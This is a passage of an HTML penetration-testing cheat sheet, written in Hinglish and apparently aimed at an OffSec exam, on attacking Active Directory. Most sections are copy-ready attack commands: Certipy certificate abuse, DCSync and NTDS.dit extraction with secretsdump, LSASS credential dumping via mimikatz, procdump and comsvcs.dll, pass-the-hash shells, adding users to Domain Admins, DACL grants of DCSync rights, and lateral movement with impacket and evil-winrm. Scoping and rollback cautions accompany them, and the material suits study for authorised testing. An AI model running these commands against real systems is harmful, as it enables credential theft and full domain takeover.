+# gMSA hash — NT hash use karke ek justified service:
+nxc smb "$TARGET" -u '<gmsa-account>$' -H "$NTLMHASH"
+</code></pre>
+<h3>Universal gate</h3><ol><li>Exact source, principal, local/domain scope aur material type likho.</li><li>Lockout/policy, DNS/time, route aur exposed protocol check karo.</li><li>Ek justified host ke khilaf ek read/authentication proof chalao.</li><li>Authentication ko authorization/admin/code execution se alag record karo.</li><li>Uske baad hi evidence se supported koi doosri jaani-pehchaani service ya host test karo.</li><li>Ticket/key/hash files surakshit rakho aur kaam khatm hone par temporary environment variables hata do.</li></ol>
+</details>
+
+<details id="ref-9-6b-v19-bloodhound-edge-execution-desk">
+<summary>🧭 9.6D BloodHound Edge Execution Desk — Saabit Karo, Action Lo, Verify Karo, Restore Karo</summary>
+<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Graph edge batata hai ki principal object ke saath kya kar sakta hai. Yeh saabit nahi karta ki aapka current credential format, ticket, token, DNS, route, protocol, host policy ya installed tool syntax us path ko execute kar sakta hai. Copy-ready commands ke liye <strong>Windows</strong> mein interactive planner use karo.</p>
+<h3>Five-line edge record</h3>
+<pre class="ref-code"><code class="language-text">SOURCE JO MERE CONTROL MEIN HAI:
+EDGE + TARGET OBJECT LIKHO:
+PREREQUISITES PROVE HO GAYE:
+SABSE CHHOTA ACTION + EXPECTED RESULT:
+PEHLE KI HAALAT / ROLLBACK / VERIFICATION:</code></pre>
+<table><thead><tr><th>Edge</th><th>Pehle saabit karna zaroori</th><th>Minimum preferred branch</th><th>Close / restore</th></tr></thead><tbody>
+<tr><td>GenericAll / GenericWrite → user</td><td>Exact target type aur writable attribute; PKINIT prerequisites ya WriteSPN</td><td>Supported ho to Shadow Credentials auto workflow; warna targeted Kerberoast</td><td>Key/SPN list ko saved pre-state se compare karo; saari values kabhi clear mat karo</td></tr>
+<tr><td>AddMember / group control</td><td>Exact group aur current membership</td><td>Sirf ek controlled principal jodo</td><td>Use karne ke liye fresh token; bilkul wahi membership hatao aur dobara padho</td></tr>
+<tr><td>ForceChangePassword</td><td>Exact user, service-account impact, koi safer path nahi</td><td>Sirf zaroori ho tab ek compliant reset</td><td>Purane password ke bina koi safe generic rollback nahi; impact record karo</td></tr>
+<tr><td>WriteDacl</td><td>Exact object, supported minimum right, DACL backup file</td><td>Ek minimum ACE grant karo</td><td>Exact backup restore karo aur compare karo</td></tr>
+<tr><td>WriteOwner</td><td>Original owner bilkul sahi record kiya gaya</td><td>Ownership sirf minimum DACL change tak ke bridge ke roop mein lo</td><td>DACL restore karo, phir original owner, phir dono dobara padho</td></tr>
+<tr><td>AddKeyCredentialLink</td><td>2016+ schema/DC aur kaam karta PKINIT/CA</td><td>Ek target ke khilaf Certipy shadow auto</td><td>Auto-cleanup confirm karo; zaroorat ho to sirf record ki gayi device ID hatao</td></tr>
+<tr><td>AllowedToAct / RBCD</td><td>SPN wala controlled computer/service; 2012+ target; impersonated user delegable hai</td><td>Ek delegate, phir ek service/FQDN-matched ticket</td><td>Sirf wahi delegate hatao; legitimate entries kabhi flush mat karo</td></tr>
+<tr><td>AdminTo / CanPSRemote / CanRDP</td><td>Fresh edge, exact hostname/IP, reachable service aur policy</td><td>Ek exposed protocol use karo</td><td>Session band karo; us protocol se bane token ko dobara baseline karo</td></tr>
+<tr><td>ReadLAPSPassword</td><td>Host se mapped exact computer object</td><td>Ek computer padho; locally authenticate karo</td><td>Read-only; secret ko unrelated hosts par reuse mat karo</td></tr>
+<tr><td>ReadGMSAPassword</td><td>Exact gMSA aur kaam ka SPN/relationship</td><td>LDAP se padho, ek account validate karo</td><td>Read-only; return hue hash ko surakshit rakho</td></tr>
+<tr><td>DCSync</td><td>Exact domain par GetChanges + GetChangesAll ka combination</td><td>Pehle sirf zaroori account dump karo</td><td>Read-only; output surakshit rakho aur report evidence bacha kar rakho</td></tr>
+</tbody></table>
+<h3>Failure order — tools randomly mat badlo</h3>
+<ol><li>Dobara confirm karo ki graph source wahi identity hai jo aap abhi control karte hain aur edge stale nahi hua hai.</li><li>Exact DC/host FQDN resolve karo aur route, ports aur domain time check karo.</li><li>Authentication ko authorization se alag rakho; protocol aur account format record karo.</li><li>Object type, zaroori attribute, schema/DC level, CA/PKINIT, SPN aur Protected Users/delegation restrictions check karo.</li><li>Installed <code>-h</code> chalao; wrapper names aur arguments write-up se alag ho sakte hain.</li><li>Saabit hue kaaran ko theek karke wahi hypothesis ek baar dobara try karo. Agar koi naya evidence nahi milta, to path ko park kar do.</li></ol>
+<p><strong>Is release ke liye frozen sources:</strong> SpecterOps BloodHound CE edge documentation; Fortra Impacket <code>dacledit.py</code>, <code>owneredit.py</code> aur <code>rbcd.py</code>; Certipy command/post-exploitation reference; BloodyAD User Guide; targetedKerberoast README. Installed local help aur live official exam rules hi authoritative rehte hain.</p>
+</details>
+
+<details id="ref-9-7-ad-cs-esc1-esc17-decision-tree">
+<summary>🎫 9.7 AD CS --- ESC1/4/8/13/15/16/17 Decision Tree — baaki Certipy output mein</summary>
+<blockquote>
+<p>✅ <strong>MANUAL ENUMERATION/VALIDATION</strong> · <code>[REQ:DOMAIN_CREDS]</code> · action ki legality maayne rakhti hai; relay path ke hisse ke roop mein prohibited spoofing/poisoning use mat karo.</p>
+</blockquote>
+<p><code>[AD:ADCS]</code></p>
+<p>Yeh card sirf ESC1/4/8/13/15/16/17 cover karta hai — ESC family ka baaki hissa
+<code>certipy find</code> output se aata hai, is card se nahi. Neeche wali
+list ko poori ESC1–ESC17 family mat samjho.</p>
+<pre class="ref-code"><code class="language-text">CA DHOONDHO
+   ↓
+TEMPLATES ENUMERATE KARO
+   ↓
+KAUN ENROLL KAR SAKTA HAI?
+   ↓
+KAUN TEMPLATE MODIFY KAR SAKTA HAI?
+   ↓
+SUBJECT / SAN PAR CONTROL HAI?
+   ↓
+EKU / CLIENT AUTHENTICATION HAI?
+   ↓
+MANAGER KI APPROVAL?
+   ↓
+AUTHORIZED SIGNATURES CHAHIYE?
+   ↓
+CERTIFICATE MAPPING KAISI HAI?
+   ↓
+CA LEVEL KI PERMISSIONS?
+   ↓
+ESC1–ESC17
+</code></pre>
+<p>Tool:</p>
+<p><a data-pre-exam-only href="https://github.com/ly4k/Certipy" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/Certipy ↗</a></p>
+<h3>Current Certipy workflow — pehle installed version verify karo</h3>
+<pre class="ref-code"><code class="language-bash">certipy -v
+
+# ✓ Enabled/vulnerable AD CS configuration enumerate karo:
+certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip $DC_IP -enabled -vulnerable -stdout
+
+# Detailed output save karo:
+certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip $DC_IP -enabled -vulnerable -text -output adcs
+
+# Manual request example — SIRF tab jab tumne exact template/CA path validate kar liya ho.
+# CA-NAME / TEMPLATE-NAME placeholders hain: asal values apne
+# upar wale `certipy find` output se copy karo (finding ka CA naam aur template naam):
+CA='<ca-name-from-certipy-find>'
+TEMPLATE='<template-name-from-certipy-find>'
+certipy req -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip $DC_IP \
+  -ca "$CA" -template "$TEMPLATE"
+# Baaki ESC paths (ESC2/3/5/6/7/9/10/11/12/14) ka is card mein koi alag command nahi hai
+# — matching `certipy find` finding se kaam karo: uske template/CA/
+# permissions padho, exact prerequisite validate karo, aur sirf tab us finding se req banao.
+# Jis ESC ko ye card cover nahi karta uske liye template naam andaze se mat banao.
+
+# Us certificate se authenticate karo jo tumne validated path se legitimately liya:
+ls *.pfx  # req <user>.pfx likhta hai, certificate.pfx nahi
+certipy auth -pfx <user>.pfx -dc-ip $DC_IP  # ls se asal filename use karo
+</code></pre>
+<blockquote>
+<p><strong>Rule:</strong> <code>find</code> enumeration hai. <code>req</code>, <code>shadow</code>, <code>relay</code>, template modification, ya doosre state-changing/abuse actions se pehle exact permission validate karo aur pakka karo ki action khud spoofing/poisoning jaise exam-prohibited technique par nirbhar nahi hai.</p>
+</blockquote>
+<p>Key questions:</p>
+<ul>
+<li>[ ] Enroll kaun kar sakta hai?</li>
+<li>[ ] Template ko modify kaun kar sakta hai?</li>
+<li>[ ] Kya requester subject/SAN control kar sakta hai?</li>
+<li>[ ] Kya certificate authentication ki ijazat deta hai?</li>
+<li>[ ] Kya manager approval zaroori hai?</li>
+<li>[ ] Kya authorized signatures zaroori hain?</li>
+<li>[ ] Certificate AD principal se kaise map hota hai?</li>
+<li>[ ] Kya CA ka khud abuse ho sakta hai?</li>
+</ul>
+</details>
+
+<details id="ref-9-7a-v16-adcs-fast-matrix">
+<summary>🎯 9.7A AD CS Fast ESC Matrix — ESC1/4/8/13/15/16/17 — baaki Certipy output mein</summary>
+<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Enumeration ke liye <code>certipy find</code> use karo, phir exact path manually validate karo. Current Certipy 5.1.0 ne ESC4 aur ESC17 support explicitly joda/badhaaya hai.</p>
+<table>
+<thead><tr><th>Path</th><th>Signal</th><th>Saabit karna zaroori</th><th>Agli jaanch</th></tr></thead>
+<tbody>
+<tr><td>ESC1</td><td>Enrollee subject/SAN deta hai</td><td>Auth-capable EKU + enrollment rights + koi rokne wala approval/signature nahi</td><td>Template flags + exact principal enrollment ACL</td></tr>
+<tr><td>ESC4</td><td>Template object write/control</td><td>Current identity security-relevant template attributes modify kar sakti hai</td><td>Template config read/backup karo; minimum change aur rollback pehchaano</td></tr>
+<tr><td>ESC8</td><td>HTTP enrollment endpoint</td><td>Relay-compatible auth/config + permitted exam action</td><td><strong>RULE-SENSITIVE:</strong> prohibited spoofing/poisoning use mat karo</td></tr>
+<tr><td>ESC13</td><td>Issuance policy / group linkage</td><td>Certificate policy kaam ke group/security context se map hoti hai</td><td>Policy OIDs + linked group + enrollment rights</td></tr>
+<tr><td>ESC15</td><td>Schema/template behavior</td><td>Arbitrary application policies ke liye exact template/server conditions</td><td>Server + template schema/version + Certipy finding details</td></tr>
+<tr><td>ESC16</td><td>Certificate mapping weakness</td><td>Exact CA/KDC mapping configuration</td><td>Mapping mode + certificate attributes + patch state</td></tr>
+<tr><td>ESC17</td><td>Server-auth certificate path</td><td>Exact template flags/rights aur downstream impersonation prerequisite</td><td>Poori chain validate karo, sirf ESC label nahi</td></tr>
+</tbody></table>
+<p>Neeche wala <code>certipy find</code> block usi enumeration ki teesri copy tha (9.0A §3 aur 9.7 mein pehle se hai) — delete kar diya gaya; 9.7 ka workflow use karo. Yeh matrix sirf upar wali per-ESC signal/proof mapping jodta hai.</p>
+</details>
+
+<details id="ref-9-7b-v16-certighost-cve-2026-54121">
+<summary>👻 9.7B Certighost — CVE-2026-54121 Prerequisite Decision Card</summary>
+<p><span class="v16-ref-tier v16-ref-sensitive">△ RULE-SENSITIVE</span><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Yeh "AD CS installed → domain admin" nahi hai. Microsoft kai environmental prerequisites document karta hai. Rogue/relay-style services shuru karne wale kisi bhi PoC se pehle action ko current OffSec rules ke khilaf parkho.</p>
+<pre class="ref-code"><code class="language-text">ENTERPRISE CA MAUJOOD HAI?
+        ↓ haan
+CA JULY 2026 FIX KE LIYE AFFECTED / UNPATCHED HAI?
+        ↓ haan
+MACHINE-CERTIFICATE TEMPLATE / CHASE RAASTE SE ENROLLMENT HOGA?
+        ↓ haan
+VALID LOW-PRIV DOMAIN ACCOUNT HAI?
+        ↓ haan
+MACHINE PRINCIPAL BANA/CONTROL KAR SAKTE HO?
+  default MachineAccountQuota YA pehle se controlled computer
+        ↓ haan
+KYA CA CONTROLLED HOST TAK TCP 445 + TCP 389 PAR ROUTE KAR SAKTA HAI?
+        ↓ haan
+KYA OPERATOR DC/CA KE ZAROORI LDAP/KERBEROS/RPC RAASTON TAK PAHUNCH SAKTA HAI?
+        ↓ haan
+SIRF AB: candidate Certighost path
+
+Kisi prerequisite par NO → CVE ko working path mat samjho.</code></pre>
+<h3>Faisla-kun flag + CA/template gate</h3>
+<pre class="ref-code"><code class="language-text"># CA host par, agar tum CA policy padh sakte ho — decisive flag:
+certutil -getreg policy\EditFlags
+# EDITF_ENABLECHASECLIENTDC dhoondho. Agar ye set NAHI hai, to Certighost
+# chase path laagu nahi hota — is CVE ko park kar do.
+# CA/template gate: CA ek Enterprise CA hona chahiye jo ek
+# machine-certificate template de raha ho jismein controlled machine account
+# enroll kar sake. Matching CA/template nahi = koi path nahi, CVE kuch bhi kahe.</code></pre>
+<pre class="ref-code"><code class="language-bash"># KALI-SIDE gate (low-priv domain user aam taur par CA host par kuch chala nahi sakta,
+# isliye upar wala certutil check tumhari position se aksar un-runnable hota hai):
+# CA + templates Kali se enumerate karo aur gate wahan check karo:
+certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip $DC_IP -enabled -stdout
+# Dhoondho: ek Enterprise CA + ek machine-certificate template jismein controlled
+# machine account enroll kar sake. Output mein matching CA/template nahi = koi
+# path nahi, CVE kuch bhi kahe — CA host ko chhue bina use park kar do.
+# PoC: is file mein koi verified PoC repo/commit record nahi hai — card sirf
+# ek blog link cite karta hai. Koi Certighost PoC tab tak mat chalao jab tak repo/commit
+# verify na ho jaye aur current exam rules dobara check na ho jayein.</code></pre>
+<p><strong>PoC:</strong> public Certighost PoCs rogue/relay-style SMB/LDAP listeners shuru karte hain — neeche linked Microsoft Defender blog mein references dekho aur use se pehle exact PoC repo/commit verify karo. <strong>Koi bhi PoC chalane se pehle current exam rules dobara check karo</strong>; yeh card triage hai, approval nahi.</p>
+<p>Microsoft ke published prerequisites mein Enterprise CA, machine-certificate enrollment, controlled/new machine account path, CA-se-attacker SMB/LDAP reachability, aur ek valid domain account shamil hain. July 14, 2026 security update iska durable fix hai.</p>
+<p><strong>Important exam note:</strong> kyunki public Certighost PoCs mein controlled SMB/LDAP listeners aur authentication/challenge handling shamil hai, use se pehle exact current exam rule interpretation dobara check karo. Yeh note ek triage card hai, PoC ki blanket approval nahi.</p>
+<p>Primary: <a data-pre-exam-only href="https://techcommunity.microsoft.com/blog/MicrosoftThreatProtectionBlog/detecting-cve-2026-54121-certighost-with-microsoft-defender/4542861" target="_blank" rel="noopener noreferrer">https://techcommunity.microsoft.com/blog/MicrosoftThreatProtectionBlog/detecting-cve-2026-54121-certighost-with-microsoft-defender/4542861 ↗</a></p>
+</details>
+
+<details id="ref-9-8-acl-delegation-machine-account-methodology">
+<summary>◆ 9.8 ACL / Delegation / Machine Account Methodology</summary>
+<p><code>[AD:ACL]</code></p>
+<p>Prioritize:</p>
+<pre class="ref-code"><code class="language-text">GenericAll
+GenericWrite
+WriteDACL
+WriteOwner
+WriteProperty
+AddMember
+ForceChangePassword
+msDS-KeyCredentialLink
+msDS-AllowedToActOnBehalfOfOtherIdentity
+SPN likh sakte ho
+</code></pre>
+<p>Delegation:</p>
+<pre class="ref-code"><code class="language-text">Unconstrained
+Constrained
+RBCD
+</code></pre>
+<p>Har interesting ACL ke liye:</p>
+<pre class="ref-code"><code class="language-text">KISKE paas permission hai?
+        ↓
+KIS object par?
+        ↓
+KAUNSA exact attribute/action badla ja sakta hai?
+        ↓
+Woh change KAUNSA privilege deta hai?
+        ↓
+KYA ISE DOOSRE OBJECT TAK CHAIN KIYA JA SAKTA HAI?
+</code></pre>
+</details>
+<details id="ref-9-9-domain-compromise-final-steps">
+<summary>💀 9.9 Domain Compromise --- Final Steps</summary>
+<pre class="ref-code"><code class="language-bash"># ── DCSYNC (pehle ek account) ──
+# Chahiye: DCSync rights (DA, ya ACL se granted)
+# Pehle: sirf wahi account jo objective ko chahiye:
+impacket-secretsdump $DOMAIN/admin@$DC -just-dc-user Administrator -dc-ip "$DC_IP"
+impacket-secretsdump $DOMAIN/admin@$DC -just-dc-ntlm -just-dc-user Administrator -dc-ip "$DC_IP"   # Sirf NTLM, ek account
+# Full-domain dump SIRF tab jab objective use maange — noisy aur slow hai:
+impacket-secretsdump $DOMAIN/admin@$DC -outputfile loot/hashes/domain_hashes
+# Mimikatz:
+lsadump::dcsync /domain:$DOMAIN /user:krbtgt
+lsadump::dcsync /domain:$DOMAIN /user:Administrator  # pehle ek user; /all /csv sirf aakhri upaay hai
+
+# ── NTDS.DIT NIKAALNA ──
+# Agar DCSync nahi kar sakte lekin DC par SYSTEM hai:
+# VSS shadow copy se:
+mkdir C:\temp
+vssadmin create shadow /for=C:
+# Shadow index confirm karo — ye hamesha 1 nahi hota (pehle se maujood shadow use badal deta hai):
+vssadmin list shadows
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy&lt;INDEX-FROM-LIST-SHADOWS&gt;\Windows\NTDS\ntds.dit C:\temp\
+dir C:\temp\ntds.dit  # verify karo ki copy land hui (size > 0) — chup-chaap galat index copy success nahi hai
+reg save HKLM\SYSTEM C:\temp\SYSTEM
+# Cleanup — jo shadow copy tumne banayi use delete karo, warna woh DC par bani rehti hai:
+vssadmin delete shadows /for=C: /quiet
+# Files Kali par transfer karo, phir:
+impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL
+
+# ── PASS-THE-HASH DA ──
+# $TARGET = ek justified host (woh host jiske khilaf tum validate kar rahe ho — $IP is
+# file mein undefined tha; ye chalane se pehle target define karo):
+export TARGET='<target-ip>'
+impacket-psexec $DOMAIN/Administrator@$TARGET -hashes :NTLMHASH
+impacket-wmiexec $DOMAIN/Administrator@$TARGET -hashes :NTLMHASH
+evil-winrm -i $TARGET -u Administrator -H NTLMHASH
+nxc smb $TARGET -u Administrator -H NTLMHASH -x 'whoami'
+
+# ── DA HASH KO PEHLE EK JUSTIFIED HOST PAR VALIDATE KARO ──
+# Us host se shuru karo jo pehle se reachable/relevant dikha hai; auth aur admin alag alag record karo.
+nxc smb $TARGET -u Administrator -H NTLMHASH
+# Sirf tab jab provenance prove kare ki ye usi exact host par local/SAM credential hai:
+nxc smb $TARGET -u Administrator -H NTLMHASH --local-auth
+# Sirf observed in-scope services / Credential Debt se expand karo; /24 par blanket-spray mat karo.
+
+# ── LSASS DUMP KARO (aur creds ke liye) ──
+# Pehle gate — LSASS dumping AV/EDR-monitored hai aur host crash kar sakta hai:
+whoami /priv | findstr SeDebug
+# Mimikatz ke andar, privilege::debug sekurlsa se PEHLE aata hai:
+#   privilege::debug
+# Dump method ko pehle ek NON-LSASS process par test karo; sirf tab LSASS ko chhuo.
+# Agar EDR/AV block ya alert kare, to ruko — andhe tareeke se doosra dumper mat try karo.
+# Admin shell se:
+# Tareeka 1 — Mimikatz:
+privilege::debug
+sekurlsa::logonpasswords
+# Tareeka 2 — Task Manager (GUI): processes → lsass.exe → Create dump file chuno
+# Tareeka 3 — ProcDump se:
+procdump.exe -ma lsass.exe lsass.dmp
+# Method 4 — comsvcs.dll (koi extra tool nahi):
+rundll32.exe C:\windows\System32\comsvcs.dll MiniDump (Get-Process lsass).Id C:\temp\lsass.dmp full
+# Method 5 — Pypykatz (Kali par parse karo):
+pypykatz lsa minidump lsass.dmp
+</code></pre>
+</details>
+<details id="ref-9-10-acl-dacl-abuse">
+<summary>🔐 9.10 ACL / DACL Abuse</summary>
+<p><code>[AD:ACL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── EXPLOITABLE ACEs DHOONDHO ──
+# PowerView:
+Find-InterestingDomainAcl -ResolveGUIDs | Where-Object {$_.IdentityReferenceName -eq "lowprivuser"}
+# Current user ke liye saare writable ACEs:
+Get-ObjectAcl -SamAccountName * -ResolveGUIDs | Where-Object {$_.ActiveDirectoryRights -match "GenericAll|GenericWrite|WriteDacl|WriteOwner|WriteProperty" -and $_.IdentityReferenceName -match "lowprivuser"}
+
+# BloodHound bhi ye dikhata hai (laal edges)
+
+# ── USER PAR GENERICALL ──
+# Password badlo:
+net user target '<generated-password>' /domain  # placeholder — use generate karo, record karo, andaze wala password kabhi paste mat karo
+# PowerShell:
+$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
+Set-ADAccountPassword -Identity target -NewPassword $pass -Reset -Confirm:$false
+# Agle login par password reset force karo:
+Set-ADUser target -ChangePasswordAtLogon $true
+
+# ── GROUP PAR GENERICALL / GENERICWRITE ──
+# Member jodo:
+net group "Domain Admins" lowprivuser /add /domain  # sirf tab jab edge plan use verify kare; baad mein hatao: net group "Domain Admins" lowprivuser /delete /domain
+Add-ADGroupMember -Identity "Domain Admins" -Members lowprivuser
+
+# ── WRITEDACL ──
+# Khud ko DCSync grant karo — SIRF 9.6D edge-desk gate ke baad (DACL padho
+# aur pehle uska backup lo; 9.6A dekho). PowerView ka "-Rights DCSync" form
+# UNVERIFIED hai aur yahan nahi diya gaya. Verified alternative (pehle installed
+# impacket-dacledit -h se confirm karo):
+impacket-dacledit -action write -rights DCSync -target "DC=domain,DC=com" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"
+# Isse DS-Replication-Get-Changes / Get-Changes-All ACEs grant hote hain.
+# Phir DCSync — pehle ek account (9.9 dekho).
+
+# ── WRITEOWNER ──
+# Ownership lo, phir modify karo:
+Set-DomainObjectOwner -Identity target -OwnerIdentity attacker
+Add-ObjectACL -TargetIdentity target -PrincipalIdentity attacker -Rights All
+
+# ── FORCECHANGEPASSWORD ──
+$pass = ConvertTo-SecureString "<generated-password>" -AsPlainText -Force
+Set-DomainUserPassword -Identity target -AccountPassword $pass
+
+# ── ADDMEMBER ──
+Add-ADGroupMember -Identity "Domain Admins" -Members attacker
+net group "Domain Admins" attacker /add /domain  # sirf tab jab edge plan use verify kare; baad mein hatao: net group "Domain Admins" attacker /delete /domain
+</code></pre>
+</details>
+<details id="ref-9-11-lateral-movement-in-ad">
+<summary>🏃 9.11 AD mein Lateral Movement</summary>
+<p><code>[AD:LATERAL]</code></p>
+<pre class="ref-code"><code class="language-bash"># $TARGET = har line ke liye ek justified host (IP/FQDN) — $IP is file mein undefined tha,
+# isliye neeche har line $TARGET use karti hai. Line chalane se pehle use define karo:
+#   export TARGET='<target-host>'
+# ── REMOTE CODE EXECUTION (jo open hai uske hisaab se chuno) ──
+# WinRM (5985): evil-winrm
+# SMB (445): psexec, smbexec, atexec
+# WMI (135): wmiexec
+# DCOM (135): dcomexec
+# SSH (22): ssh
+# RDP (3389): xfreerdp
+
+# ── IMPACKET SUITE ──
+impacket-psexec $DOMAIN/user@$TARGET               # Service banata hai, binary upload karta hai
+impacket-psexec $DOMAIN/user@$TARGET -hashes :NTLMHASH
+impacket-wmiexec $DOMAIN/user@$TARGET              # WMI — koi service nahi banti
+impacket-smbexec $DOMAIN/user@$TARGET              # SMB — disk par koi binary nahi
+impacket-atexec $DOMAIN/user@$TARGET "whoami"      # Task scheduler se chalta hai
+impacket-dcomexec $DOMAIN/$AUTH_USER@$TARGET_HOST 'cmd.exe /c whoami' -object MMC20  # DCOM
+
+# ── nxc ──
+nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'           # cmd
+nxc smb $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -X 'Get-Process'      # PowerShell
+nxc winrm $TARGET -u "$AUTH_USER" -p "$AUTH_PASS" -x 'whoami'
+nxc smb $TARGET -u admin -H HASH  # Pehle ek justified host validate karo; kisi bhi expansion ke liye Credential Debt use karo
+
+# ── EVIL-WINRM ──
+evil-winrm -i $TARGET -u "$AUTH_USER" -p "$AUTH_PASS"
+# Tool upload karo:
+upload /tmp/winPEAS.exe
+# Is interactive target shell se flag wahin capture karo:
+ipconfig
+copy C:\Users\Administrator\Desktop\proof.txt C:\Users\Public\proof.txt
+type C:\Users\Public\proof.txt  # evidence ek known path mein, wahan nahi jahan shell shuru hua tha
+
+# ── WINRM ENABLE KARO (local admin se) ──
+# Pehle check karo ki WinRM pehle se enabled tha ya nahi; sirf tab use enable karo:
+#   winrm enumerate winrm/config/listener
+Enable-PSRemoting -Force  # kaam ho jaye to rollback: Disable-PSRemoting -Force
+winrm quickconfig -quiet
+netsh advfirewall firewall add rule name="WinRM" dir=in action=allow protocol=TCP localport=5985
+</code></pre>
+</details>
+<hr/>
+<details id="ref-9-x-standalone-fast-path-foothold-root-without-wandering">
+<summary>🎯 9.x STANDALONE FAST PATH — Foothold → Root, Bina Bhatke</summary>
+<p><code>[AD:FLOW]</code></p>
+<h3>Foothold triage</h3>
+<pre class="ref-code"><code class="language-text">SAARE TCP PORTS
+   ↓
+SERVICE VERSION + HOSTNAME/VHOST
+   ↓
+ANONYMOUS / DEFAULT CREDS / MILE HUE CREDS
+   ↓
+WEB SOURCE + ROBOTS + BACKUPS + CONFIG + .git DEKHO
+   ↓
+HAATH SE WEB TESTING
+   ↓
+EXACT PRODUCT/BUILD + CVE KE PREREQUISITES
+   ↓
+FOOTHOLD
+</code></pre>
+<p>Jab kai paths hon, unhe rank karo:</p>
+<pre class="ref-code"><code class="language-text">1. Credentials / khule hue secrets
+2. Saaf dikhte writable/upload/file-read/command primitives
+3. Exact version se match karta known exploit, prerequisites ke saath
+4. Complex ya unstable exploit chain
+</code></pre>
+<h3>Linux shell ke baad pehle 5 minute</h3>
+<p>12.11 dekho (Linux situational awareness — HAMESHA YAHIN SE SHURU KARO) — <code>id</code> / <code>sudo -l</code> / SUID / capability checks wahin hain aur yahan dobara nahi diye gaye, taaki dono copies alag-alag na ho jaayein. Phir turant <code>pspy</code>/LinPEAS parallel mein shuru karo, saath mein cron/systemd, credentials, writable services/scripts aur internal listeners manually check karte hue.</p>
+<h3>Windows shell ke baad pehle 5 minute</h3>
+<p>13.0 (Windows post-shell workflow) aur 13.1 dekho — <code>whoami /all</code> / <code>whoami /priv</code> / <code>schtasks</code> / <code>sc query</code> checks wahin hain aur yahan dobara nahi diye gaye.</p>
+<p>PrivescCheck ke liye neeche wala report command chalao, phir munasib ho to WinPEAS/Seatbelt chalao aur <strong>output dhyaan se padho</strong>.</p>
+<pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"</code></pre>
+<p>Haal ke 2026 pass feedback mein baar-baar woh time barbaad hone ki baat aayi hai jo tools chalane lekin unke results nazarandaaz karne se hota hai.</p>
+<h3>"Kitchen sink" ka matlab random NAHI hai</h3>
+<p>Automated enumeration tabhi kaam ka hai jab aapke paas baseline ho. Ek chhoti shortlist rakho:</p>
+<pre class="ref-code"><code class="language-text">ZYAADA BHAROSA / BEECH KA BHAROSA
+KAM BHAROSA / PARK KIYA HUA
+</code></pre>
+<p>Pehle high-confidence paths par kaam karo.</p>
+</details>
